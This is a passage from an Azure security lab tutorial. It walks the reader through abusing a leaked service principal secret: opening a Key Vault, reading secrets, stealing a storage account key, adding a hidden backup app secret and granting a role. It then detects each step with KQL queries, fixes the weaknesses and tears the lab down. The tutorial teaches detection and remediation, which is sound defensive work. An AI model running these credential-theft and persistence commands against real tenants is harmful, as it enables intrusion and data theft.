+            <p>Azure splits its records by where a request goes, which decides what each query can see.</p>
+            <figure class="diagram-figure" id="log-map">
+          <svg viewBox="0 0 640 236" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Three kinds of request and the log each one lands in. Changes to Azure resources go to the Activity Log. Reads of secrets and files go to resource logs, which are off until you turn them on. Changes to applications go to the Entra audit log." width="640" height="236">
+            <g font-family="system-ui, Segoe UI, sans-serif">
+              <rect width="640" height="236" rx="8" fill="#ffffff"/>
+              <text x="20" y="28" font-size="14" font-weight="700" fill="#0f172a">What the attacker does</text>
+              <text x="350" y="28" font-size="14" font-weight="700" fill="#0f172a">Where it is recorded</text>
+              <rect x="20" y="42" width="270" height="52" rx="6" fill="#e0f2fe" stroke="#0369a1"/>
+              <text x="34" y="64" font-size="14" font-weight="700" fill="#0f172a">Changes a resource</text>
+              <text x="34" y="83" font-size="13" fill="#0f172a">vault policy, storage keys, roles</text>
+              <line x1="290" y1="68" x2="336" y2="68" stroke="#0369a1" stroke-width="2"/><path d="M336 62 L348 68 L336 74 z" fill="#0369a1"/>
+              <text x="358" y="64" font-size="14" font-weight="700" fill="#0f172a">Activity Log (AzureActivity)</text>
+              <text x="358" y="83" font-size="13" fill="#0f172a">always on, free, kept for 90 days</text>
+              <rect x="20" y="106" width="270" height="52" rx="6" fill="#e0f2fe" stroke="#0369a1"/>
+              <text x="34" y="128" font-size="14" font-weight="700" fill="#0f172a">Reads what is inside</text>
+              <text x="34" y="147" font-size="13" fill="#0f172a">a secret, a file</text>
+              <line x1="290" y1="132" x2="336" y2="132" stroke="#0369a1" stroke-width="2"/><path d="M336 126 L348 132 L336 138 z" fill="#0369a1"/>
+              <text x="358" y="128" font-size="14" font-weight="700" fill="#0f172a">Resource logs</text>
+              <text x="358" y="147" font-size="13" fill="#0f172a">off until you turn them on</text>
+              <rect x="20" y="170" width="270" height="52" rx="6" fill="#e0f2fe" stroke="#0369a1"/>
+              <text x="34" y="192" font-size="14" font-weight="700" fill="#0f172a">Changes an application</text>
+              <text x="34" y="211" font-size="13" fill="#0f172a">a new secret, a new owner</text>
+              <line x1="290" y1="196" x2="336" y2="196" stroke="#0369a1" stroke-width="2"/><path d="M336 190 L348 196 L336 202 z" fill="#0369a1"/>
+              <text x="358" y="192" font-size="14" font-weight="700" fill="#0f172a">Entra audit log (AuditLogs)</text>
+              <text x="358" y="211" font-size="13" fill="#0f172a">kept for seven days on the free edition</text>
+            </g>
+          </svg>
+          <figcaption>One attack leaves pieces in three places. The middle row is missing by default.</figcaption>
+        </figure>
+            <p>Create the workspace, capped at 1 GB a day to limit what a mistake can cost, and point the logs at it.</p>
+<div class="code-block" data-lang="bash"><pre>WORKSPACE_ID=$(az monitor log-analytics workspace create \
+  --resource-group "$RG" --workspace-name "$LAB" --location "$LOCATION" \
+  --retention-time 30 --quota 1 --query id --output tsv)
+VAULT_ID=$(az keyvault show --name "$LAB" --resource-group "$RG" \
+  --query id --output tsv)
+BLOB_ID=$(az storage account show --name "$LAB" --resource-group "$RG" \
+  --query id --output tsv)/blobServices/default
+az monitor diagnostic-settings subscription create --name csoh-lab-activity \
+  --location "$LOCATION" --workspace "$WORKSPACE_ID" --output none \
+  --logs '[{"category":"Administrative","enabled":true}]'
+az monitor diagnostic-settings create --name csoh-lab-vault \
+  --resource "$VAULT_ID" --workspace "$WORKSPACE_ID" --output none \
+  --logs '[{"category":"AuditEvent","enabled":true}]' \
+  --export-to-resource-specific true
+az monitor diagnostic-settings create --name csoh-lab-blob \
+  --resource "$BLOB_ID" --workspace "$WORKSPACE_ID" --output none \
+  --logs '[{"category":"StorageRead","enabled":true}]'</pre></div>
+            <p>Now open the Entra admin center (<code>entra.microsoft.com</code>) and look at <strong>Entra ID &gt; Monitoring &amp; health &gt; Audit logs</strong>. Do not skip this. On the free edition, Microsoft <a href="https://learn.microsoft.com/en-us/entra/identity/monitoring-health/reference-reports-data-retention" target="_blank" rel="noopener noreferrer">starts collecting these logs the first time you open Entra ID</a>.</p>
+            <p><strong>Optional: export the Entra audit log too.</strong> In the same place, open <strong>Diagnostic settings</strong>, tick <strong>AuditLogs</strong>, and choose this workspace. Microsoft says these logs <a href="https://learn.microsoft.com/en-us/entra/identity/monitoring-health/howto-configure-diagnostic-settings" target="_blank" rel="noopener noreferrer">can take up to three days to start arriving</a>, so this lab reads them in the portal and gives the query as an extra.</p>
+
+            <h3>4. Make some normal traffic, and wait</h3>
+            <p>Read your own secret and file once, as yourself. It proves the logs work, and shows what ordinary use looks like.</p>
+<div class="code-block" data-lang="bash"><pre>az keyvault secret show --vault-name "$LAB" --name db-password \
+  --query value --output tsv
+az storage blob download --account-name "$LAB" --container-name loot \
+  --name loot.txt --file check.txt --auth-mode key --output none</pre></div>
+            <p>In the portal, open the workspace, choose <strong>Logs</strong>, switch the editor to KQL mode, and run:</p>
+<div class="code-block" data-lang="kql"><pre>union withsource=TableName isfuzzy=true
+    AzureActivity, AZKVAuditLogs, StorageBlobLogs
+| summarize Events = count(), Latest = max(TimeGenerated) by TableName</pre></div>
+            <p>A table does not exist until its first record arrives, and <code>isfuzzy=true</code> lets the query run while some are missing. With none of the three there yet, it <a href="https://learn.microsoft.com/en-us/kusto/query/union-operator" target="_blank" rel="noopener noreferrer">returns an error</a>, so wait and run it again. Do not attack until all three are listed. If one stays away, repeat the two commands above.</p>
+            <div class="comparison-table"><table>
+                <thead><tr><th scope="col">What you are waiting for</th><th scope="col">Microsoft's figure</th></tr></thead>
+                <tbody>
+                    <tr><th scope="row">First data after creating a diagnostic setting</th><td><a href="https://learn.microsoft.com/en-us/azure/azure-monitor/data-collection/diagnostic-settings" target="_blank" rel="noopener noreferrer">Within 90 minutes</a></td></tr>
+                    <tr><th scope="row">Activity Log events after that</th><td><a href="https://learn.microsoft.com/en-us/azure/azure-monitor/logs/data-ingestion-time" target="_blank" rel="noopener noreferrer">3 to 20 minutes</a></td></tr>
+                    <tr><th scope="row">Vault and storage events after that</th><td>Usually 3 to 10 minutes (same page)</td></tr>
+                    <tr><th scope="row">Entra logs, first export to a workspace</th><td>Up to three days</td></tr>
+                </tbody>
+            </table></div>
+
+            <h3>5. Attack it</h3>
+            <p>You are now someone who found <code>APP_ID</code> and <code>CLIENT_SECRET</code> in a leaked pipeline file. Note the time, then sign in.</p>
+<div class="code-block" data-lang="bash"><pre>date -u
+atk login --service-principal --username "$APP_ID" \
+  --password="$CLIENT_SECRET" --tenant "$TENANT_ID" --output table</pre></div>
+            <p>Nothing asked for a second factor. Microsoft's required multifactor authentication <a href="https://learn.microsoft.com/en-us/entra/identity/authentication/concept-mandatory-multifactor-authentication" target="_blank" rel="noopener noreferrer">does not apply to service principals</a>. If the CLI says it found no subscriptions, the role has not taken effect yet: that <a href="https://learn.microsoft.com/en-us/azure/role-based-access-control/troubleshooting" target="_blank" rel="noopener noreferrer">can take up to 10 minutes</a>.</p>
+
+            <p><strong>Look around.</strong> See what exists, what this identity may do, and whether the vault is open.</p>
+<div class="code-block" data-lang="bash"><pre>atk resource list --resource-group "$RG" --output table
+atk role assignment list --scope "$RG_ID" \
+  --fill-principal-name false --output table
+atk keyvault secret list --vault-name "$LAB" --output table</pre></div>
+            <p>The first two should work. The third should be refused, because Owner of the resource group is not on the vault's own access list.</p>
+
+            <p><strong>Open the vault.</strong> An Owner can edit that list. So can a Contributor: Microsoft <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/rbac-access-policy" target="_blank" rel="noopener noreferrer">warns</a> that under access policies, any role that can write to the vault can grant itself the contents.</p>
+<div class="code-block" data-lang="bash"><pre>atk keyvault set-policy --name "$LAB" --resource-group "$RG" \
+  --object-id "$SP_OID" --secret-permissions get list --output none
+atk keyvault secret list --vault-name "$LAB" --output table
+atk keyvault secret show --vault-name "$LAB" --name db-password \
+  --query value --output tsv</pre></div>
+
+            <p><strong>Take the storage key.</strong> With it, the thief no longer needs the application. The key <a href="https://learn.microsoft.com/en-us/azure/storage/common/storage-account-keys-manage" target="_blank" rel="noopener noreferrer">opens everything in the account</a> until someone changes it.</p>
+<div class="code-block" data-lang="bash"><pre>STOLEN_KEY=$(atk storage account keys list --account-name "$LAB" \
+  --resource-group "$RG" --query "[0].value" --output tsv)
+atk storage blob list --account-name "$LAB" --container-name loot \
+  --account-key "$STOLEN_KEY" --output table
+atk storage blob download --account-name "$LAB" --container-name loot \
+  --name loot.txt --file stolen.txt --account-key "$STOLEN_KEY" --output none
+cat stolen.txt</pre></div>
+
+            <p><strong>Leave a second secret.</strong> Try it as the application first.</p>
+<div class="code-block" data-lang="bash"><pre>atk ad app credential reset --id "$APP_ID" --append --display-name backup</pre></div>
+            <p>Expect a refusal. Owner is an Azure role, and applications live in Entra ID, which has separate permissions. Storm-2949 was stopped the same way. Someone who owns the app registration <a href="https://learn.microsoft.com/en-us/graph/api/application-addpassword" target="_blank" rel="noopener noreferrer">can add secrets to it</a>, though, so play an attacker who has also taken over the developer's account. That is you, so use <code>az</code>.</p>
+<div class="code-block" data-lang="bash"><pre>SECOND_SECRET=$(az ad app credential reset --id "$APP_ID" --append \
+  --display-name backup --query password --output tsv)</pre></div>
+            <p>Without <code>--append</code>, this command would have wiped the first secret and somebody would have noticed. With it, both work.</p>
+
+            <p><strong>Hand out a role.</strong> Give the managed identity Contributor on the resource group.</p>
+<div class="code-block" data-lang="bash"><pre>atk role assignment create --assignee-object-id "$IDENTITY_OID" \
+  --assignee-principal-type ServicePrincipal --role Contributor \
+  --scope "$RG_ID" --output none</pre></div>
+            <p>This access survives deleting the application. To use it, the attacker would need code running on a resource that has the identity attached. The lab has none, so it stops here.</p>
+
+            <h3>6. Find each step</h3>
+            <p>Wait about 20 minutes, then run these one at a time in the workspace.</p>
+
+            <h4>Someone changed who can open a vault</h4>
+<div class="code-block" data-lang="kql"><pre>AzureActivity
+| where TimeGenerated &gt; ago(1d)
+| where OperationNameValue in~ (
+    "Microsoft.KeyVault/vaults/write",
+    "Microsoft.KeyVault/vaults/accessPolicies/write")
+| where ActivityStatusValue startswith "Succ"
+| project TimeGenerated, Caller, CallerIpAddress,
+          OperationNameValue, _ResourceId</pre></div>
+            <p>You should see the attacker's change. A person appears in <code>Caller</code> as an email address. An application appears as an ID, which should match <code>echo "$SP_OID"</code>. Deployments create this row too, so in production leave out the identity that deploys your vaults and alert on the rest.</p>
+
+            <h4>The same identity then read the secrets</h4>
+            <p>Applications read secrets all day. A reader that let itself in within the last hour is far rarer, so this query joins the two logs.</p>
+<div class="code-block" data-lang="kql"><pre>let ObjectId =
+    "http://schemas.microsoft.com/identity/claims/objectidentifier";
+let Changes = AzureActivity
+| where OperationNameValue in~ (
+    "Microsoft.KeyVault/vaults/write",
+    "Microsoft.KeyVault/vaults/accessPolicies/write")
+| where ActivityStatusValue startswith "Succ"
+| project ChangeTime = TimeGenerated, Actor = tostring(Claims_d[ObjectId]),
+          Vault = tolower(_ResourceId);
+AZKVAuditLogs
+| where OperationName in ("SecretGet", "SecretList") and HttpStatusCode == 200
+| extend Actor = coalesce(tostring(Identity.claim[ObjectId]),
+                          tostring(Identity.claim.oid)),
+         Vault = tolower(_ResourceId)
+| join kind=inner Changes on Actor, Vault
+| where TimeGenerated between (ChangeTime .. (ChangeTime + 1h))
+| summarize Reads = count(), FirstRead = min(TimeGenerated),
+            Secrets = make_set(Id)
+    by Actor, Vault, ChangeTime, CallerIpAddress</pre></div>
+            <p>A deployment that creates a vault and then reads from it would match as well, which is why a rule needs an owner who knows what a normal deployment looks like. To see the attacker's refused first try, run <code>AZKVAuditLogs | where HttpStatusCode == 403</code>. Key Vault <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/howto-logging" target="_blank" rel="noopener noreferrer">logs requests it turns down</a>.</p>
+
+            <h4>Someone asked for storage keys</h4>
+<div class="code-block" data-lang="kql"><pre>AzureActivity
+| where TimeGenerated &gt; ago(1d)
+| where OperationNameValue
+    =~ "Microsoft.Storage/storageAccounts/listKeys/action"
+| where ActivityStatusValue startswith "Succ"
+| summarize Calls = count(), Latest = max(TimeGenerated)
+    by Caller, CallerIpAddress, _ResourceId</pre></div>
+            <p>Your own address will be here as well, because <code>--auth-mode key</code> fetched the key for you in step 4. Real tenants have the same noise. Learn which callers are normal, then alert on a new one.</p>
+
+            <h4>Files were read with an account key</h4>
+<div class="code-block" data-lang="kql"><pre>StorageBlobLogs
+| where TimeGenerated &gt; ago(1d)
+| where AuthenticationType == "AccountKey" and OperationName == "GetBlob"
+| extend SourceIp = tostring(split(CallerIpAddress, ":")[0])
+| project TimeGenerated, AccountName, Uri, SourceIp,
+          UserAgentHeader, RequesterObjectId</pre></div>
+            <p><code>RequesterObjectId</code> should be empty. A key carries no name, so the log cannot say who used it. The best you can do is compare <code>SourceIp</code> with the callers in the previous query. In this lab that does not separate you from the attacker, because both ran from your computer.</p>
+
+            <h4>An application gave someone a role</h4>
+<div class="code-block" data-lang="kql"><pre>AzureActivity
+| where TimeGenerated &gt; ago(1d)
+| where OperationNameValue =~ "Microsoft.Authorization/roleAssignments/write"
+| extend Body = tolower(tostring(parse_json(Properties).requestbody))
+| where isnotempty(Body)
+| extend Grant = parse_json(Body).properties
+| extend GrantedTo = tostring(Grant.principalid),
+         Scope = tostring(Grant.scope),
+         RoleId = extract("([^/]+)$", 1, tostring(Grant.roledefinitionid))
+| where Caller !contains "@"
+| project TimeGenerated, Caller, CallerIpAddress, GrantedTo, RoleId, Scope</pre></div>
+            <p>The start event carries the request body and the success event does not, so this query keeps the start event and can include attempts that failed. <code>GrantedTo</code> should match <code>echo "$IDENTITY_OID"</code>, and <code>RoleId</code> should be <code>b24988ac-6180-42a0-ab88-20f7382dd24c</code>, <a href="https://learn.microsoft.com/en-us/azure/role-based-access-control/built-in-roles/privileged" target="_blank" rel="noopener noreferrer">Contributor's ID</a>. Owner is <code>8e3af657-a8ff-443c-a75c-2fe8c4bcb635</code>. Remove the <code>"@"</code> line to include roles given out by people.</p>
+
+            <h4>An application gained a second secret</h4>
+            <p>In the Entra admin center, open <strong>Entra ID &gt; Monitoring &amp; health &gt; Audit logs</strong> and look for the activity <strong>Update application</strong> with <strong>Certificates and secrets management</strong> in its name. You should find the second secret, with your account as the actor. The first may be missing, because you made it before you opened Entra ID in step 3. If you exported the log and it has arrived, the same search in KQL is:</p>
+<div class="code-block" data-lang="kql"><pre>AuditLogs
+| where OperationName has "Certificates and secrets management"
+| mv-expand Target = TargetResources
+| project TimeGenerated, Result, Application = tostring(Target.displayName),
+          Actor = coalesce(tostring(InitiatedBy.user.userPrincipalName),
+                           tostring(InitiatedBy.app.displayName))</pre></div>
+            <p>While you are there, open <strong>Sign-in logs</strong> and the service principal tab to see the attacker's sign-in.</p>
+
+            <h3>7. Fix it, then attack again</h3>
+            <p><strong>Take away the roles.</strong> Remove the attacker's grant and the Owner role. Then give the application the one thing it needs: reading files in this storage account.</p>
+<div class="code-block" data-lang="bash"><pre>STORAGE_ID="$RG_ID/providers/Microsoft.Storage/storageAccounts/$LAB"
+az role assignment delete --assignee-object-id "$IDENTITY_OID" \
+  --role Contributor --scope "$RG_ID"
+az role assignment delete --assignee-object-id "$SP_OID" \
+  --role Owner --scope "$RG_ID"
+az role assignment create --assignee-object-id "$SP_OID" \
+  --assignee-principal-type ServicePrincipal \
+  --role "Storage Blob Data Reader" --scope "$STORAGE_ID" --output none</pre></div>
+            <p><strong>Move the vault to roles.</strong> The switch <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/rbac-guide" target="_blank" rel="noopener noreferrer">cancels every access policy</a>, the attacker's and yours. Access then comes from roles, which only an identity that can assign roles can give out. Microsoft's pages disagree about whether a Contributor could switch the vault back. The one linked above says that takes permission to assign roles, and <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/access-control-default" target="_blank" rel="noopener noreferrer">a newer one</a> says permission to write to the vault is enough. Keep the first query in step 6, because a switch back is a write to the vault. On a vault in use, create the matching roles first or its applications will lose access.</p>
+            <p><strong>Turn off storage keys.</strong> Requests signed with a key, stolen or not, are <a href="https://learn.microsoft.com/en-us/azure/storage/common/shared-key-authorization-prevent" target="_blank" rel="noopener noreferrer">refused from then on</a>. If you cannot do that on a real account, replace the stolen key with <code>az storage account keys renew</code>.</p>
+<div class="code-block" data-lang="bash"><pre>az keyvault update --name "$LAB" --resource-group "$RG" \
+  --enable-rbac-authorization true --output none
+az storage account update --name "$LAB" --resource-group "$RG" \
+  --allow-shared-key-access false --output none</pre></div>
+            <p>Give the role changes 10 minutes, then try again as the attacker. The first three should fail. The last should work, because reading files is now the application's whole job.</p>
+<div class="code-block" data-lang="bash"><pre>atk keyvault secret list --vault-name "$LAB"
+atk storage account keys list --account-name "$LAB" --resource-group "$RG"
+atk storage blob list --account-name "$LAB" --container-name loot \
+  --account-key "$STOLEN_KEY"
+atk storage blob list --account-name "$LAB" --container-name loot \
+  --auth-mode login --output table</pre></div>
+            <p><strong>Delete the secrets.</strong> List them first. There are two, and removing only the one you knew about would leave <code>backup</code> working.</p>
+<div class="code-block" data-lang="bash"><pre>az ad app credential list --id "$APP_ID" \
+  --query "[].{name:displayName, keyId:keyId, ends:endDateTime}" \
+  --output table
+for KEY_ID in $(az ad app credential list --id "$APP_ID" \
+  --query "[].keyId" --output tsv); do
+  az ad app credential delete --id "$APP_ID" --key-id "$KEY_ID"
+done</pre></div>
+            <p>A token the attacker already holds keeps working until it expires, <a href="https://learn.microsoft.com/en-us/entra/identity-platform/access-tokens#token-lifetime" target="_blank" rel="noopener noreferrer">by default 60 to 90 minutes</a> after it was issued. That is why the roles came off first.</p>
+            <p>A real application would now get in without a stored secret. Inside Azure, use a managed identity. From a pipeline elsewhere, such as GitHub, use <a href="https://learn.microsoft.com/en-us/entra/workload-id/workload-identity-federation" target="_blank" rel="noopener noreferrer">workload identity federation</a>, where Azure trusts a short-lived token from the pipeline. The <a href="../non-human-identity.html">non-human identity guide</a> covers both.</p>
+        </section>
+
+        <section id="gaps">
+            <h2>What did the logs miss?</h2>
+            <p>Before you delete the lab, compare what you did with what you can prove.</p>
+            <div class="comparison-table"><table>
+                <thead><tr><th scope="col">Attack step</th><th scope="col">ATT&amp;CK technique</th><th scope="col">What the logs leave out</th></tr></thead>
+                <tbody>
+                    <tr><th scope="row">Signed in as the app</th><td>T1078.004 Cloud Accounts</td><td>Visible in the portal. It cannot reach your workspace without P1 or P2, so the free edition gives you nothing to alert on.</td></tr>
+                    <tr><th scope="row">Listed resources and roles</th><td>T1580 Cloud Infrastructure Discovery</td><td>The Activity Log <a href="https://learn.microsoft.com/en-us/azure/azure-monitor/fundamentals/activity-log" target="_blank" rel="noopener noreferrer">does not usually record reads</a>. Expect no trace.</td></tr>
+                    <tr><th scope="row">Opened and read the vault</th><td>T1555.006 Cloud Secrets Management Stores</td><td>Without the vault's diagnostic setting, you would see the door open and never know which secrets were read.</td></tr>
+                    <tr><th scope="row">Read a file with the key</th><td>T1530 Data from Cloud Storage</td><td>Who did it. A key has no name.</td></tr>
+                    <tr><th scope="row">Added a second secret</th><td>T1098.001 Additional Cloud Credentials</td><td>The refused attempt was a request to Microsoft Graph, whose request log needs P1 or P2.</td></tr>
+                    <tr><th scope="row">Granted a role</th><td>T1098.003 Additional Cloud Roles</td><td>Nothing here. A grant refused for lack of permission, though, <a href="https://learn.microsoft.com/en-us/azure/azure-monitor/fundamentals/activity-log-schema" target="_blank" rel="noopener noreferrer">is not recorded</a>.</td></tr>
+                </tbody>
+            </table></div>
+            <p>The last row matters when you tune. An attacker poking at resources they cannot touch leaves nothing in the Activity Log, so do not build a rule that waits for a burst of refused changes. The <a href="../azure-security.html#misconfigs">Azure security guide</a> lists other settings that leave you blind.</p>
+        </section>
+
+        <section id="teardown">
+            <h2>Tear it all down</h2>
+            <p>Deleting the resource group is not enough. The subscription's diagnostic setting, the application and the deleted vault all live outside it. Run this as yourself, even if you stopped half way. An error saying something was not found means there was nothing to remove.</p>
+<div class="code-block" data-lang="bash"><pre>. ~/csoh-azure-lab/lab.env
+STORAGE_ID="$RG_ID/providers/Microsoft.Storage/storageAccounts/$LAB"
+atk logout
+az monitor diagnostic-settings subscription delete \
+  --name csoh-lab-activity --yes
+az monitor diagnostic-settings delete --name csoh-lab-vault \
+  --resource "$RG_ID/providers/Microsoft.KeyVault/vaults/$LAB"
+az monitor diagnostic-settings delete --name csoh-lab-blob \
+  --resource "$STORAGE_ID/blobServices/default"
+az monitor log-analytics workspace delete --resource-group "$RG" \
+  --workspace-name "$LAB" --force --yes
+az ad app delete --id "$APP_ID"
+az group delete --name "$RG" --yes
+az keyvault purge --name "$LAB"</pre></div>
+            <ul>
+                <li><strong>The vault.</strong> A deleted vault <a href="https://learn.microsoft.com/en-us/azure/key-vault/general/soft-delete-overview" target="_blank" rel="noopener noreferrer">stays recoverable</a> for the retention period, seven days here, and holds its name. <code>purge</code> removes it now.</li>
+                <li><strong>The application.</strong> It belongs to the tenant. After deletion it is <a href="https://learn.microsoft.com/en-us/entra/identity-platform/howto-restore-app" target="_blank" rel="noopener noreferrer">suspended for 30 days</a>. To finish the job, open <strong>App registrations &gt; Deleted applications</strong> in the Entra admin center and delete it permanently.</li>
+                <li><strong>The Entra export.</strong> If you made one in step 3, delete it on the page where you created it.</li>
+            </ul>
+            <p>Then check:</p>
+<div class="code-block" data-lang="bash"><pre>az group exists --name "$RG"
+az keyvault list-deleted --query "[?name=='$LAB'].name" --output tsv
+az ad app list --display-name csoh-lab-deploy --query "[].appId" --output tsv
+az monitor diagnostic-settings subscription list --output table</pre></div>
+            <p>You want <code>false</code>, then two empty answers, then a list without <code>csoh-lab-activity</code>. When you have them, delete the local copy with <code>rm -r ~/csoh-azure-lab</code>, which holds the attacker's sign-in folder and the files you downloaded. Leave the budget in place, and look at Cost Management again in two days.</p>
+        </section>
+
+        <section id="mistakes">
+            <h2>Common mistakes</h2>
+            <ul>
+                <li><strong>Attacking before the logs flow.</strong> The Activity Log keeps 90 days of history in the portal whatever you do. Vault and storage reads are recorded only once a diagnostic setting exists, so an attack you ran too early leaves no trace of them.</li>
+                <li><strong>Searching for the wrong ID.</strong> If a query for the application comes back empty, try <code>SP_OID</code> in place of <code>APP_ID</code>.</li>
+                <li><strong>Reading an empty result as good news.</strong> Run the query from step 4 first. If the table has no recent rows, you have a logging problem.</li>
+                <li><strong>Mixing up <code>az</code> and <code>atk</code>.</strong> A command that works when it should fail was probably run as you. <code>atk account show</code> tells you who the attacker is.</li>
+                <li><strong>A tenant that blocks app secrets.</strong> An administrator can <a href="https://learn.microsoft.com/en-us/entra/identity/enterprise-apps/configure-app-management-policies" target="_blank" rel="noopener noreferrer">forbid them by policy</a>, and step 2 then fails. That is a good control, and a sign that you may be in the wrong tenant.</li>
+            </ul>
+        </section>
+
+        <section id="next" class="cta-section">
+            <h2>Where next</h2>
+            <ul>
+                <li><a href="../detection-engineering.html">Detection engineering</a>: turn these queries into rules with owners, tests and tuning.</li>
+                <li><a href="cloudtrail-siem-detection.html">CloudTrail to SIEM</a>: the same idea on AWS, with a full log pipeline.</li>
+                <li><a href="../howto/azure-policy.html">Azure Policy</a>: refuse weak settings, such as storage keys, when somebody tries to deploy them.</li>
+                <li><a href="../breaches/storm-2949-entra-sspr.html">Storm-2949, technical version</a>: the operation names to watch, from a real case.</li>
+            </ul>
+        </section>
+
+        <aside class="author-card"><picture><source srcset="/img/authors/shawn-nunley.webp" type="image/webp"><img class="author-card__avatar" src="/img/authors/shawn-nunley.jpg" alt="Shawn Nunley" width="80" height="80" loading="lazy" decoding="async"></picture><div class="author-card__body"><p class="author-card__kicker">About the author</p><p class="author-card__name"><a href="/about-shawn-nunley.html" rel="author">Shawn Nunley</a></p><p class="author-card__bio">Founder of Cloud Security Office Hours and Solutions Architect at Wiz. In technology since 1983 and in cloud since the early colocation era at Exodus Communications (1999), now specializing in cloud security across AWS, Azure, and Google Cloud. <a href="/about-shawn-nunley.html">Read more →</a></p></div></aside>
+    </main>
+
+  <footer>
+    <div class="footer-content">
+      <div class="footer-section footer-about">
+        <h3>CSOH</h3>
+        <p>A free community for cloud security professionals. Weekly Zoom sessions and curated resources.</p>
+      </div>
+      <div class="footer-section footer-support">
+        <h3>Support CSOH</h3>
+        <p>Free since 2023, and staying that way. If it has helped you, a coffee covers the hosting.</p>
+        <a href="https://buymeacoffee.com/csoh" class="footer-coffee" target="_blank" rel="noopener noreferrer"><span class="footer-coffee-icon" aria-hidden="true">&#9749;</span> Buy me a coffee</a>
+      </div>
+    </div>
+    <div class="footer-bottom">
+      <p>&copy; 2023-2026 Cloud Security Office Hours</p>
+      <ul class="footer-legal">
+        <li><a href="../about.html">About</a></li>
+        <li><a href="../privacy.html">Privacy</a></li>
+        <li><a href="../code-of-conduct.html">Code of Conduct</a></li>
+        <li><a href="../security-policy.html">Security</a></li>
+        <li><a href="../accessibility.html">Accessibility</a></li>
+        <li><a href="../how-we-research.html#report">Report an error</a></li>
+      </ul>
+    </div>
+  </footer>
+
+    <script src="/main.js?v=0f3aeb89" integrity="sha384-25eHml9H+0x2OpkEhYFQdXD33XViGsvY8x/ZNbsDew0V5t4faOB69OEEs4frauVW"
+        defer></script>
+  <script data-goatcounter="https://csoh.goatcounter.com/count" src="/vendor/goatcounter-count.js?v=3f953505" defer integrity="sha384-giWJd09NcqQxGPr7QOj2SnrbkGi0q9fwpqxIMnr4O6m1Q/1cWUGd1fl0nSm5Gr0d"></script>
+</body>
+
+</html>
